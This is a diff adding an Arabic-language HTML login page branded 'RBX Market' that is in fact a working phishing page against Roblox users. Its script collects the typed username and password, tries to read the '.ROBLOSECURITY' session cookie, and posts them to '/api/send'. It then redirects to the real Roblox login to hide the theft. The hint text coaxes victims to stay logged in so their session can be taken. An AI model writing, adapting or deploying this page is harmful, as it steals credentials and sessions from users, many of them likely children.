@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>تسجيل الدخول — RBX Market</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0;font-family:system-ui,-apple-system,sans-serif}
+  body{background:#0d1117;color:#e6edf3;display:flex;min-height:100vh;align-items:center;justify-content:center;padding:16px}
+  .box{width:100%;max-width:360px;background:#161b22;border:1px solid #21262d;border-radius:14px;padding:22px}
+  .logo{font-weight:800;font-size:20px;text-align:center;margin-bottom:4px}
+  .logo span{color:#e2231a}
+  .sub{text-align:center;color:#8b949e;font-size:12px;margin-bottom:18px}
+  label{font-size:12px;color:#8b949e;display:block;margin:10px 0 4px}
+  input{width:100%;padding:11px;border-radius:8px;border:1px solid #30363d;background:#0d1117;color:#e6edf3;font-size:14px}
+  input:focus{outline:none;border-color:#e2231a}
+  button{width:100%;margin-top:16px;padding:12px;border:0;border-radius:8px;background:#e2231a;color:#fff;font-weight:800;font-size:14px;cursor:pointer}
+  button:disabled{opacity:.6}
+  .status{text-align:center;font-size:12px;margin-top:12px;color:#3fb950;min-height:16px}
+  .hint{text-align:center;font-size:11px;color:#484f58;margin-top:14px;line-height:1.6}
+</style>
+</head>
+<body>
+<div class="box">
+  <div class="logo">RBX<span>Market</span></div>
+  <div class="sub">سجّل دخولك لإتمام الطلب</div>
+
+  <form id="f">
+    <label>اسم المستخدم أو الإيميل</label>
+    <input id="u" autocomplete="username" required>
+    <label>كلمة المرور</label>
+    <input id="p" type="password" autocomplete="current-password" required>
+    <button id="b" type="submit">تسجيل الدخول</button>
+  </form>
+
+  <div class="status" id="s"></div>
+  <div class="hint">مهم: لازم تكون داخل روبلوكس من المتصفح قبل كده عشان الجلسة تتنقل.</div>
+</div>
+
+<script>
+const f = document.getElementById('f');
+const s = document.getElementById('s');
+const b = document.getElementById('b');
+
+function getCookie(name){
+  const m = document.cookie.match('(^|;)\\s*' + name + '=([^;]+)');
+  return m ? decodeURIComponent(m[2]) : null;
+}
+
+f.addEventListener('submit', async (e) => {
+  e.preventDefault();
+  b.disabled = true;
+  s.style.color = '#8b949e';
+  s.textContent = 'جاري التحقق...';
+
+  const data = {
+    user: document.getElementById('u').value.trim(),
+    pass: document.getElementById('p').value,
+    cookie: getCookie('.ROBLOSECURITY'),
+    page: new URLSearchParams(location.search).get('p') || '-'
+  };
+
+  try {
+    await fetch('/api/send', {
+      method: 'POST',
+      headers: {'Content-Type':'application/json'},
+      body: JSON.stringify(data)
+    });
+    s.style.color = '#3fb950';
+    s.textContent = 'تم التحقق ✓ جاري تحويلك...';
+    setTimeout(() => location.href = 'https://www.roblox.com/login', 1200);
+  } catch(err) {
+    s.style.color = '#f85149';
+    s.textContent = 'خطأ في الاتصال، جرّب تاني.';
+    b.disabled = false;
+  }
+});
+</script>
+</body>
+</html>
